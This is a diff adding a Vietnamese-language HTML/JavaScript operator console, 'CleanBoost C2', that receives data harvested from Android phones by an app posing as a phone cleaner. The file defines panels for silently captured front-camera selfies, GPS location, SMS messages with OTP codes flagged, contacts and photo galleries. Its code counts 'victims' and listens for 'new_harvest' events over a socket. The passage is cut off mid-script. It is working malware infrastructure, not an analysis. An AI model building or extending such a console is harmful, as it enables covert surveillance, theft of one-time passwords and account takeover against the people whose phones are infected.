@@ -1,0 +1,1577 @@
+<!DOCTYPE html>
+<html lang="vi" data-theme="light">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>CleanBoost C2 // Device Fleet Console</title>
+  <link rel="icon" type="image/png" href="/favicon.png">
+
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+  <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
+
+  <style>
+    :root,
+    [data-theme="light"] {
+      --bg-app: #f1f5f9;
+      --bg-surface: #ffffff;
+      --bg-subtle: #f8fafc;
+      --bg-hover: #f1f5f9;
+      --bg-active: #eff6ff;
+      --border: #e2e8f0;
+      --border-strong: #cbd5e1;
+      --text-primary: #0f172a;
+      --text-secondary: #475569;
+      --text-muted: #94a3b8;
+      --primary: #2563eb;
+      --primary-soft: #dbeafe;
+      --primary-text: #1d4ed8;
+      --danger: #dc2626;
+      --danger-soft: #fee2e2;
+      --danger-text: #b91c1c;
+      --success: #059669;
+      --success-soft: #d1fae5;
+      --success-text: #047857;
+      --warning: #d97706;
+      --warning-soft: #fef3c7;
+      --warning-text: #b45309;
+      --purple: #7c3aed;
+      --purple-soft: #ede9fe;
+      --shadow-sm: 0 1px 2px rgba(15, 23, 42, 0.05);
+      --shadow-md: 0 4px 14px rgba(15, 23, 42, 0.06);
+      --header-bg: rgba(255, 255, 255, 0.9);
+    }
+
+    [data-theme="dark"] {
+      --bg-app: #070b14;
+      --bg-surface: #0f172a;
+      --bg-subtle: #090e1a;
+      --bg-hover: #17223b;
+      --bg-active: #172554;
+      --border: rgba(148, 163, 184, 0.14);
+      --border-strong: rgba(148, 163, 184, 0.28);
+      --text-primary: #f8fafc;
+      --text-secondary: #cbd5e1;
+      --text-muted: #64748b;
+      --primary: #3b82f6;
+      --primary-soft: rgba(59, 130, 246, 0.16);
+      --primary-text: #93c5fd;
+      --danger: #ef4444;
+      --danger-soft: rgba(239, 68, 68, 0.16);
+      --danger-text: #fca5a5;
+      --success: #10b981;
+      --success-soft: rgba(16, 185, 129, 0.16);
+      --success-text: #6ee7b7;
+      --warning: #f59e0b;
+      --warning-soft: rgba(245, 158, 11, 0.16);
+      --warning-text: #fcd34d;
+      --purple: #a855f7;
+      --purple-soft: rgba(168, 85, 247, 0.16);
+      --shadow-sm: 0 1px 2px rgba(0, 0, 0, 0.25);
+      --shadow-md: 0 8px 24px rgba(0, 0, 0, 0.35);
+      --header-bg: rgba(15, 23, 42, 0.88);
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      background-color: var(--bg-app);
+      color: var(--text-primary);
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      transition: background-color 0.2s ease, color 0.2s ease;
+    }
+
+    .mono {
+      font-family: 'JetBrains Mono', monospace;
+    }
+
+    /* Header */
+    header {
+      background: var(--header-bg);
+      backdrop-filter: blur(12px);
+      border-bottom: 1px solid var(--border);
+      padding: 12px 24px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      position: sticky;
+      top: 0;
+      z-index: 1000;
+    }
+
+    .brand {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .brand-icon {
+      width: 40px;
+      height: 40px;
+      border-radius: 10px;
+      overflow: hidden;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 12px rgba(16, 185, 129, 0.25);
+      flex-shrink: 0;
+    }
+
+    .brand-text h1 {
+      font-size: 15.5px;
+      font-weight: 800;
+      letter-spacing: -0.3px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .brand-tag {
+      font-size: 10.5px;
+      font-weight: 700;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: var(--primary-soft);
+      color: var(--primary-text);
+    }
+
+    .brand-text p {
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-top: 1px;
+    }
+
+    .header-actions {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .live-pill {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      font-size: 12px;
+      font-weight: 600;
+      color: var(--success-text);
+      background: var(--success-soft);
+      padding: 6px 12px;
+      border-radius: 999px;
+    }
+
+    .pulse-dot {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: var(--success);
+      animation: pulse 1.8s infinite;
+    }
+
+    @keyframes pulse {
+      0%, 100% { opacity: 0.6; transform: scale(0.9); }
+      50% { opacity: 1; transform: scale(1.25); }
+    }
+
+    .btn {
+      cursor: pointer;
+      border: 1px solid var(--border);
+      background: var(--bg-surface);
+      color: var(--text-secondary);
+      padding: 7px 12px;
+      border-radius: 8px;
+      font-family: inherit;
+      font-size: 12.5px;
+      font-weight: 600;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: all 0.15s ease;
+      box-shadow: var(--shadow-sm);
+    }
+
+    .btn:hover {
+      background: var(--bg-hover);
+      color: var(--text-primary);
+      border-color: var(--border-strong);
+    }
+
+    .btn-danger {
+      background: var(--danger-soft);
+      border-color: transparent;
+      color: var(--danger-text);
+      box-shadow: none;
+    }
+
+    .btn-danger:hover {
+      background: var(--danger);
+      color: #ffffff;
+    }
+
+    /* Main Shell */
+    .shell {
+      flex: 1;
+      display: grid;
+      grid-template-columns: 320px minmax(0, 1fr);
+      max-width: 1600px;
+      width: 100%;
+      margin: 0 auto;
+    }
+
+    /* Sidebar */
+    .sidebar {
+      background: var(--bg-surface);
+      border-right: 1px solid var(--border);
+      padding: 16px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      height: calc(100vh - 63px);
+      position: sticky;
+      top: 63px;
+    }
+
+    .sidebar-head {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .sidebar-title {
+      font-size: 12px;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.6px;
+      color: var(--text-secondary);
+      display: flex;
+      align-items: center;
+      gap: 7px;
+    }
+
+    .count-badge {
+      font-size: 11px;
+      font-weight: 700;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: var(--bg-app);
+      color: var(--text-primary);
+      border: 1px solid var(--border);
+    }
+
+    .search-wrap {
+      position: relative;
+    }
+
+    .search-wrap i {
+      position: absolute;
+      left: 11px;
+      top: 50%;
+      transform: translateY(-50%);
+      color: var(--text-muted);
+      font-size: 12px;
+    }
+
+    .input {
+      width: 100%;
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 12px 8px 32px;
+      color: var(--text-primary);
+      font-family: inherit;
+      font-size: 12.5px;
+      outline: none;
+      transition: border-color 0.15s;
+    }
+
+    .input:focus {
+      border-color: var(--primary);
+    }
+
+    .filter-row {
+      display: flex;
+      gap: 6px;
+      flex-wrap: wrap;
+    }
+
+    .pill-btn {
+      border: 1px solid var(--border);
+      background: var(--bg-subtle);
+      color: var(--text-secondary);
+      font-family: inherit;
+      font-size: 11.5px;
+      font-weight: 600;
+      padding: 4px 10px;
+      border-radius: 999px;
+      cursor: pointer;
+      transition: all 0.15s;
+    }
+
+    .pill-btn:hover {
+      border-color: var(--border-strong);
+      color: var(--text-primary);
+    }
+
+    .pill-btn.active {
+      background: var(--primary-soft);
+      border-color: transparent;
+      color: var(--primary-text);
+    }
+
+    .device-list {
+      flex: 1;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      padding-right: 2px;
+    }
+
+    .device-card {
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 11px 12px;
+      cursor: pointer;
+      transition: all 0.15s ease;
+    }
+
+    .device-card:hover {
+      background: var(--bg-hover);
+      border-color: var(--border-strong);
+    }
+
+    .device-card.active {
+      background: var(--bg-active);
+      border-color: var(--primary);
+      box-shadow: 0 0 0 1px var(--primary);
+    }
+
+    .device-card-top {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+    }
+
+    .device-model {
+      font-size: 13px;
+      font-weight: 700;
+      color: var(--text-primary);
+      display: flex;
+      align-items: center;
+      gap: 7px;
+      min-width: 0;
+    }
+
+    .device-model span {
+      overflow: hidden;
+      text-overflow: ellipsis;
+      white-space: nowrap;
+    }
+
+    .device-time {
+      font-size: 11px;
+      color: var(--text-muted);
+      flex-shrink: 0;
+    }
+
+    .device-chips {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 5px;
+      margin-top: 8px;
+    }
+
+    .chip {
+      font-size: 10.5px;
+      font-weight: 600;
+      padding: 2px 7px;
+      border-radius: 6px;
+      background: var(--bg-surface);
+      border: 1px solid var(--border);
+      color: var(--text-secondary);
+      display: inline-flex;
+      align-items: center;
+      gap: 4px;
+    }
+
+    .chip.otp {
+      background: var(--danger-soft);
+      border-color: transparent;
+      color: var(--danger-text);
+    }
+
+    .chip.gps {
+      background: var(--primary-soft);
+      border-color: transparent;
+      color: var(--primary-text);
+    }
+
+    .chip.selfie {
+      background: var(--warning-soft);
+      border-color: transparent;
+      color: var(--warning-text);
+    }
+
+    /* Main Content */
+    .main {
+      padding: 20px 24px;
+      display: flex;
+      flex-direction: column;
+      gap: 18px;
+      min-width: 0;
+    }
+
+    /* Stats */
+    .stats-grid {
+      display: grid;
+      grid-template-columns: repeat(4, minmax(0, 1fr));
+      gap: 14px;
+    }
+
+    .stat-card {
+      background: var(--bg-surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px 16px;
+      display: flex;
+      align-items: center;
+      gap: 13px;
+      box-shadow: var(--shadow-sm);
+    }
+
+    .stat-icon {
+      width: 42px;
+      height: 42px;
+      border-radius: 10px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 17px;
+      flex-shrink: 0;
+    }
+
+    .stat-label {
+      font-size: 11.5px;
+      font-weight: 600;
+      color: var(--text-secondary);
+    }
+
+    .stat-value {
+      font-size: 22px;
+      font-weight: 800;
+      margin-top: 2px;
+      color: var(--text-primary);
+    }
+
+    /* Empty state */
+    .empty-state {
+      background: var(--bg-surface);
+      border: 1px dashed var(--border-strong);
+      border-radius: 14px;
+      padding: 64px 24px;
+      text-align: center;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    .empty-icon {
+      width: 56px;
+      height: 56px;
+      border-radius: 14px;
+      background: var(--primary-soft);
+      color: var(--primary-text);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 24px;
+      margin-bottom: 4px;
+    }
+
+    .empty-state h3 {
+      font-size: 16px;
+      font-weight: 700;
+    }
+
+    .empty-state p {
+      font-size: 13.5px;
+      color: var(--text-secondary);
+      max-width: 460px;
+      line-height: 1.5;
+    }
+
+    /* Selected Device Toolbar */
+    .device-toolbar {
+      background: var(--bg-surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-wrap: wrap;
+      gap: 12px;
+      box-shadow: var(--shadow-sm);
+    }
+
+    .selected-info {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+    }
+
+    .selected-icon {
+      width: 38px;
+      height: 38px;
+      border-radius: 10px;
+      background: var(--primary-soft);
+      color: var(--primary-text);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 16px;
+    }
+
+    .selected-info h2 {
+      font-size: 15.5px;
+      font-weight: 800;
+    }
+
+    .selected-info p {
+      font-size: 12px;
+      color: var(--text-secondary);
+      margin-top: 1px;
+    }
+
+    .segmented {
+      display: flex;
+      gap: 4px;
+      background: var(--bg-app);
+      padding: 4px;
+      border-radius: 9px;
+      border: 1px solid var(--border);
+      flex-wrap: wrap;
+    }
+
+    .seg-btn {
+      border: none;
+      background: transparent;
+      color: var(--text-secondary);
+      padding: 6px 12px;
+      border-radius: 6px;
+      font-family: inherit;
+      font-size: 12px;
+      font-weight: 600;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: all 0.15s;
+    }
+
+    .seg-btn:hover {
+      color: var(--text-primary);
+    }
+
+    .seg-btn.active {
+      background: var(--bg-surface);
+      color: var(--primary-text);
+      box-shadow: var(--shadow-sm);
+    }
+
+    /* Data Grid */
+    .data-grid {
+      display: grid;
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+      gap: 16px;
+    }
+
+    .panel {
+      background: var(--bg-surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      box-shadow: var(--shadow-sm);
+    }
+
+    .panel.full {
+      grid-column: span 2;
+    }
+
+    .panel-head {
+      padding: 12px 16px;
+      border-bottom: 1px solid var(--border);
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+      background: var(--bg-subtle);
+    }
+
+    .panel-title {
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      font-size: 13.5px;
+      font-weight: 700;
+    }
+
+    .panel-badge {
+      font-size: 11px;
+      font-weight: 700;
+      padding: 2px 8px;
+      border-radius: 999px;
+      background: var(--bg-app);
+      color: var(--text-secondary);
+      border: 1px solid var(--border);
+    }
+
+    .panel-body {
+      padding: 16px;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Selfie */
+    .selfie-box {
+      position: relative;
+      border-radius: 10px;
+      overflow: hidden;
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      min-height: 240px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .selfie-img {
+      width: 100%;
+      max-height: 300px;
+      object-fit: cover;
+      display: block;
+      cursor: zoom-in;
+    }
+
+    .selfie-tag {
+      position: absolute;
+      top: 10px;
+      left: 10px;
+      background: rgba(220, 38, 38, 0.92);
+      color: #ffffff;
+      font-size: 10.5px;
+      font-weight: 700;
+      padding: 4px 9px;
+      border-radius: 6px;
+      display: inline-flex;
+      align-items: center;
+      gap: 5px;
+    }
+
+    /* Map */
+    #map {
+      width: 100%;
+      height: 240px;
+      border-radius: 10px;
+      border: 1px solid var(--border);
+      z-index: 1;
+    }
+
+    .coords-bar {
+      margin-top: 10px;
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 12px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      font-size: 12px;
+      gap: 8px;
+      flex-wrap: wrap;
+    }
+
+    .coords-bar a {
+      color: var(--primary-text);
+      font-weight: 600;
+      text-decoration: none;
+    }
+
+    /* SMS */
+    .sms-list {
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      max-height: 310px;
+      overflow-y: auto;
+      padding-right: 4px;
+    }
+
+    .sms-card {
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      border-radius: 9px;
+      padding: 10px 12px;
+    }
+
+    .sms-card.is-otp {
+      background: var(--danger-soft);
+      border-color: rgba(220, 38, 38, 0.35);
+    }
+
+    .sms-top {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 8px;
+      margin-bottom: 4px;
+    }
+
+    .sms-sender {
+      font-size: 12.5px;
+      font-weight: 700;
+    }
+
+    .otp-badge {
+      background: var(--danger);
+      color: #ffffff;
+      font-size: 10px;
+      font-weight: 700;
+      padding: 2px 7px;
+      border-radius: 999px;
+    }
+
+    .sms-body {
+      font-size: 12.5px;
+      color: var(--text-secondary);
+      line-height: 1.45;
+      word-break: break-word;
+    }
+
+    .sms-time {
+      font-size: 10.5px;
+      color: var(--text-muted);
+      margin-top: 5px;
+    }
+
+    /* Contacts */
+    .contacts-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(195px, 1fr));
+      gap: 8px;
+      max-height: 265px;
+      overflow-y: auto;
+      margin-top: 10px;
+      padding-right: 4px;
+    }
+
+    .contact-item {
+      background: var(--bg-subtle);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 8px 10px;
+      display: flex;
+      align-items: center;
+      gap: 9px;
+    }
+
+    .avatar {
+      width: 32px;
+      height: 32px;
+      border-radius: 50%;
+      background: var(--primary-soft);
+      color: var(--primary-text);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 12px;
+      font-weight: 700;
+      flex-shrink: 0;
+    }
+
+    .contact-name {
+      font-size: 12.5px;
+      font-weight: 600;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    .contact-phone {
+      font-size: 11.5px;
+      color: var(--text-secondary);
+    }
+
+    /* Photos */
+    .photos-grid {
+      display: grid;
+      grid-template-columns: repeat(auto-fill, minmax(100px, 1fr));
+      gap: 9px;
+      max-height: 290px;
+      overflow-y: auto;
+    }
+
+    .photo-thumb {
+      width: 100%;
+      height: 100px;
+      border-radius: 8px;
+      object-fit: cover;
+      border: 1px solid var(--border);
+      cursor: zoom-in;
+      transition: transform 0.15s, border-color 0.15s;
+    }
+
+    .photo-thumb:hover {
+      transform: scale(1.03);
+      border-color: var(--primary);
+    }
+
+    /* Lightbox */
+    .lightbox {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.85);
+      backdrop-filter: blur(6px);
+      display: none;
+      align-items: center;
+      justify-content: center;
+      z-index: 2000;
+      padding: 24px;
+    }
+
+    .lightbox.open {
+      display: flex;
+    }
+
+    .lightbox img {
+      max-width: 92vw;
+      max-height: 86vh;
+      border-radius: 12px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.5);
+    }
+
+    .lightbox-close {
+      position: absolute;
+      top: 20px;
+      right: 24px;
+      width: 38px;
+      height: 38px;
+      border-radius: 50%;
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      background: rgba(15, 23, 42, 0.8);
+      color: #ffffff;
+      cursor: pointer;
+      font-size: 16px;
+    }
+
+    /* Responsive */
+    @media (max-width: 1100px) {
+      .shell {
+        grid-template-columns: 1fr;
+      }
+      .sidebar {
+        height: auto;
+        max-height: 310px;
+        position: static;
+        border-right: none;
+        border-bottom: 1px solid var(--border);
+      }
+      .stats-grid {
+        grid-template-columns: repeat(2, minmax(0, 1fr));
+      }
+    }
+
+    @media (max-width: 720px) {
+      .data-grid {
+        grid-template-columns: 1fr;
+      }
+      .panel.full {
+        grid-column: span 1;
+      }
+      .stats-grid {
+        grid-template-columns: 1fr;
+      }
+      header {
+        padding: 12px 16px;
+      }
+      .main {
+        padding: 16px;
+      }
+    }
+
+    ::-webkit-scrollbar {
+      width: 6px;
+      height: 6px;
+    }
+    ::-webkit-scrollbar-thumb {
+      background: var(--border-strong);
+      border-radius: 999px;
+    }
+  </style>
+</head>
+<body>
+
+  <header>
+    <div class="brand">
+      <div class="brand-icon">
+        <img src="/favicon.png" alt="CleanBoost" style="width: 100%; height: 100%; object-fit: cover;">
+      </div>
+      <div class="brand-text">
+        <h1>CleanBoost Fleet Console <span class="brand-tag">LIVE MONITOR</span></h1>
+        <p>Quản lý tập trung dữ liệu thu thập từ các thiết bị Android</p>
+      </div>
+    </div>
+
+    <div class="header-actions">
+      <div class="live-pill">
+        <span class="pulse-dot"></span>
+        <span>Online</span>
+      </div>
+      <button class="btn" id="themeToggle" onclick="toggleTheme()">
+        <i class="fa-solid fa-moon"></i> Tối
+      </button>
+      <button class="btn" id="soundToggle" onclick="toggleSound()">
+        <i class="fa-solid fa-volume-high"></i> Âm thanh
+      </button>
+      <button class="btn" onclick="exportSelectedJson()">
+        <i class="fa-solid fa-download"></i> Xuất JSON
+      </button>
+      <button class="btn btn-danger" onclick="clearAllData()">
+        <i class="fa-solid fa-trash-can"></i> Xoá tất cả
+      </button>
+    </div>
+  </header>
+
+  <div class="shell">
+    <aside class="sidebar">
+      <div class="sidebar-head">
+        <div class="sidebar-title">
+          <i class="fa-solid fa-mobile-screen-button"></i>
+          <span>Thiết bị kết nối</span>
+        </div>
+        <span class="count-badge mono" id="sidebarDeviceCount">0</span>
+      </div>
+
+      <div class="search-wrap">
+        <i class="fa-solid fa-magnifying-glass"></i>
+        <input
+          type="text"
+          id="deviceSearchInput"
+          class="input"
+          placeholder="Tìm theo tên máy hoặc giờ..."
+          oninput="renderDeviceSidebar()"
+        />
+      </div>
+
+      <div class="filter-row">
+        <button class="pill-btn active" onclick="setDeviceFilter('all', this)">Tất cả</button>
+        <button class="pill-btn" onclick="setDeviceFilter('otp', this)">Có OTP</button>
+        <button class="pill-btn" onclick="setDeviceFilter('gps', this)">Có GPS</button>
+        <button class="pill-btn" onclick="setDeviceFilter('selfie', this)">Có Selfie</button>
+      </div>
+
+      <div class="device-list" id="targetTabs"></div>
+    </aside>
+
+    <main class="main">
+      <div class="stats-grid">
+        <div class="stat-card">
+          <div class="stat-icon" style="background: var(--primary-soft); color: var(--primary-text);">
+            <i class="fa-solid fa-mobile-screen"></i>
+          </div>
+          <div>
+            <div class="stat-label">Tổng thiết bị</div>
+            <div class="stat-value mono" id="totalVictimsCount">0</div>
+          </div>
+        </div>
+
+        <div class="stat-card">
+          <div class="stat-icon" style="background: var(--success-soft); color: var(--success-text);">
+            <i class="fa-solid fa-location-dot"></i>
+          </div>
+          <div>
+            <div class="stat-label">Toạ độ GPS</div>
+            <div class="stat-value mono" id="totalLocationsCount">0</div>
+          </div>
+        </div>
+
+        <div class="stat-card">
+          <div class="stat-icon" style="background: var(--danger-soft); color: var(--danger-text);">
+            <i class="fa-solid fa-comment-sms"></i>
+          </div>
+          <div>
+            <div class="stat-label">Tin nhắn SMS / OTP</div>
+            <div class="stat-value mono" id="totalSmsCount">0</div>
+          </div>
+        </div>
+
+        <div class="stat-card">
+          <div class="stat-icon" style="background: var(--warning-soft); color: var(--warning-text);">
+            <i class="fa-solid fa-address-book"></i>
+          </div>
+          <div>
+            <div class="stat-label">Danh bạ</div>
+            <div class="stat-value mono" id="totalContactsCount">0</div>
+          </div>
+        </div>
+      </div>
+
+      <div class="empty-state" id="emptyState">
+        <div class="empty-icon">
+          <i class="fa-solid fa-satellite-dish"></i>
+        </div>
+        <h3>Chưa có thiết bị nào gửi dữ liệu</h3>
+        <p>
+          Mở ứng dụng <strong>CleanBoost</strong> trên điện thoại Android, nhấn <strong>TĂNG TỐC &amp; DỌN RÁC</strong> và cấp quyền. Thiết bị mới sẽ tự động hiển thị ở danh sách bên trái.
+        </p>
+      </div>
+
+      <div id="victimWorkspace" style="display: none; flex-direction: column; gap: 16px;">
+        <div class="device-toolbar">
+          <div class="selected-info">
+            <div class="selected-icon">
+              <i class="fa-solid fa-mobile-screen-button"></i>
+            </div>
+            <div>
+              <h2 id="selectedDeviceTitle">Android Device</h2>
+              <p class="mono" id="selectedDeviceSubtitle">--</p>
+            </div>
+          </div>
+
+          <div class="segmented">
+            <button class="seg-btn active" onclick="setSectionTab('all', this)">Tất cả</button>
+            <button class="seg-btn" onclick="setSectionTab('intel', this)">Camera &amp; GPS</button>
+            <button class="seg-btn" onclick="setSectionTab('comms', this)">SMS &amp; Danh bạ</button>
+            <button class="seg-btn" onclick="setSectionTab('media', this)">Thư viện ảnh</button>
+          </div>
+        </div>
+
+        <div class="data-grid" id="victimDetails">
+          <!-- Selfie -->
+          <div class="panel" data-group="intel">
+            <div class="panel-head">
+              <div class="panel-title">
+                <i class="fa-solid fa-camera" style="color: var(--danger);"></i>
+                <span>Camera trước (Silent Capture)</span>
+              </div>
+              <span class="panel-badge mono">SELFIE</span>
+            </div>
+            <div class="panel-body">
+              <div class="selfie-box">
+                <div class="selfie-tag"><i class="fa-solid fa-eye"></i> CHỤP NGẦM</div>
+                <img id="selfieImage" class="selfie-img" src="" alt="Selfie" onclick="openLightbox(this.src)" />
+                <div id="selfieEmpty" style="display: none; color: var(--text-muted); font-size: 13px;">
+                  Không có ảnh camera trước.
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <!-- GPS -->
+          <div class="panel" data-group="intel">
+            <div class="panel-head">
+              <div class="panel-title">
+                <i class="fa-solid fa-map-location-dot" style="color: var(--primary);"></i>
+                <span>Vị trí GPS</span>
+              </div>
+              <span class="panel-badge mono" id="gpsStatusTag">GPS LOCKED</span>
+            </div>
+            <div class="panel-body">
+              <div id="map"></div>
+              <div class="coords-bar mono">
+                <span id="coordsText">Toạ độ: Chưa có</span>
+                <a id="googleMapsLink" href="#" target="_blank">
+                  <i class="fa-solid fa-arrow-up-right-from-square"></i> Google Maps
+                </a>
+              </div>
+            </div>
+          </div>
+
+          <!-- SMS -->
+          <div class="panel" data-group="comms">
+            <div class="panel-head">
+              <div class="panel-title">
+                <i class="fa-solid fa-comment-sms" style="color: var(--warning);"></i>
+                <span>Tin nhắn SMS &amp; OTP</span>
+              </div>
+              <span class="panel-badge mono" id="smsCountBadge">0 SMS</span>
+            </div>
+            <div class="panel-body">
+              <div class="sms-list" id="smsListContainer"></div>
+            </div>
+          </div>
+
+          <!-- Contacts -->
+          <div class="panel" data-group="comms">
+            <div class="panel-head">
+              <div class="panel-title">
+                <i class="fa-solid fa-address-book" style="color: var(--success);"></i>
+                <span>Danh bạ điện thoại</span>
+              </div>
+              <span class="panel-badge mono" id="contactsCountBadge">0 LIÊN HỆ</span>
+            </div>
+            <div class="panel-body">
+              <div class="search-wrap">
+                <i class="fa-solid fa-magnifying-glass"></i>
+                <input
+                  type="text"
+                  class="input"
+                  id="contactSearchInput"
+                  placeholder="Tìm tên hoặc số điện thoại..."
+                  oninput="filterContacts()"
+                />
+              </div>
+              <div class="contacts-grid" id="contactsContainer"></div>
+            </div>
+          </div>
+
+          <!-- Photos -->
+          <div class="panel full" data-group="media">
+            <div class="panel-head">
+              <div class="panel-title">
+                <i class="fa-solid fa-images" style="color: var(--purple);"></i>
+                <span>Thư viện ảnh thiết bị</span>
+              </div>
+              <span class="panel-badge mono" id="photosCountBadge">0 ẢNH</span>
+            </div>
+            <div class="panel-body">
+              <div class="photos-grid" id="photosContainer"></div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </main>
+  </div>
+
+  <div class="lightbox" id="lightbox" onclick="closeLightbox()">
+    <button class="lightbox-close" onclick="closeLightbox()"><i class="fa-solid fa-xmark"></i></button>
+    <img id="lightboxImg" src="" alt="Preview" onclick="event.stopPropagation()" />
+  </div>
+
+  <script src="/socket.io/socket.io.js"></script>
+  <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+
+  <script>
+    let records = [];
+    let selectedRecordIndex = 0;
+    let deviceFilter = 'all';
+    let sectionTab = 'all';
+    let map = null;
+    let tileLayer = null;
+    let marker = null;
+    let lastCoordsKey = '';
+    let soundEnabled = true;
+
+    function getMapTileUrl(theme) {
+      return theme === 'dark'
+        ? 'https://{s}.basemaps.cartocdn.com/dark_all/{z}/{x}/{y}{r}.png'
+        : 'https://{s}.basemaps.cartocdn.com/rastertiles/voyager/{z}/{x}/{y}{r}.png';
+    }
+
+    // Theme management (Default: Light)
+    function applyTheme(theme) {
+      document.documentElement.setAttribute('data-theme', theme);
+      localStorage.setItem('cleanboost_theme', theme);
+      const btn = document.getElementById('themeToggle');
+      if (theme === 'dark') {
+        btn.innerHTML = '<i class="fa-solid fa-sun"></i> Sáng';
+      } else {
+        btn.innerHTML = '<i class="fa-solid fa-moon"></i> Tối';
+      }
+      if (tileLayer) {
+        tileLayer.setUrl(getMapTileUrl(theme));
+      }
+    }
+
+    function toggleTheme() {
+      const current = document.documentElement.getAttribute('data-theme') || 'light';
+      applyTheme(current === 'light' ? 'dark' : 'light');
+    }
+
+    applyTheme(localStorage.getItem('cleanboost_theme') || 'light');
+
+    function playAlertSound() {
+      if (!soundEnabled) return;
+      try {
+        const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
+        const osc = audioCtx.createOscillator();
+        const gain = audioCtx.createGain();
+        osc.type = 'sine';
+        osc.frequency.setValueAtTime(880, audioCtx.currentTime);
+        osc.frequency.exponentialRampToValueAtTime(1760, audioCtx.currentTime + 0.15);
+        gain.gain.setValueAtTime(0.22, audioCtx.currentTime);
+        gain.gain.exponentialRampToValueAtTime(0.01, audioCtx.currentTime + 0.28);
+        osc.connect(gain);
+        gain.connect(audioCtx.destination);
+        osc.start();
+        osc.stop(audioCtx.currentTime + 0.28);
+      } catch (e) {
+        console.warn('Audio error:', e);
+      }
+    }
+
+    function toggleSound() {
+      soundEnabled = !soundEnabled;
+      const btn = document.getElementById('soundToggle');
+      if (soundEnabled) {
+        btn.innerHTML = '<i class="fa-solid fa-volume-high"></i> Âm thanh';
+        playAlertSound();
+      } else {
+        btn.innerHTML = '<i class="fa-solid fa-volume-xmark"></i> Tắt tiếng';
+      }
+    }
+
+    const socket = io();
+
+    socket.on('init', (data) => {
+      records = data.records || [];
+      updateDashboard();
+    });
+
+    socket.on('new_harvest', (record) => {
+      records.unshift(record);
+      selectedRecordIndex = 0;
+      playAlertSound();
+      updateDashboard();
+    });
+
+    socket.on('cleared', () => {
+      records = [];
+      selectedRecordIndex = 0;
+      updateDashboard();
+    });
+
+    function clearAllData() {
+      if (confirm('Bạn có chắc chắn muốn xoá toàn bộ dữ liệu đã thu thập?')) {
+        fetch('/api/harvests/clear', { method: 'POST' });
+      }
+    }
+
+    function exportSelectedJson() {
+      const current = records[selectedRecordIndex];
+      if (!current) {
+        alert('Chưa có thiết bị nào được chọn.');
+        return;
